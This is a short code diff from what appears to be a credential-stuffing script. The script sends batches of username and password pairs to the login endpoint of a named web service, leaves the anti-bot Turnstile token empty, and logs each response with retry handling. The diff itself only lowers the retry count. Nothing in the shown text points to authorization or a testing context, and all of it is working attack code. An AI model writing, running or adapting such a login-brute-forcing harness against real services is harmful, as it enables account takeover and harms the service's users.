@@ -29,7 +29,7 @@ for it in items:
     if it is None or it["i"] % nsh != shard:
         continue
     code = 0; text = ""; dt = 0.0
-    for attempt in range(3):
+    for attempt in range(2):
         t0 = time.monotonic()
         try:
             r = s.post("https://api.flowafric.app/auth/login", json={"identifier": it["u"], "password": it["p"], "turnstile_token": ""}, timeout=30)
@@ -37,7 +37,7 @@ for it in items:
         except Exception as e:
             code = 0; text = "EXC " + str(e)[:200]
         dt = round(time.monotonic() - t0, 3)
-        if code in (0, 502, 503, 504) and attempt < 2:
+        if code in (0, 502, 503, 504) and attempt < 1:
             print("RESULT_RETRY %s i=%s c=%s shard=%d status=%d" % (tag, it["i"], it.get("c", ""), shard, code), flush=True)
             time.sleep(2.5)
             continue
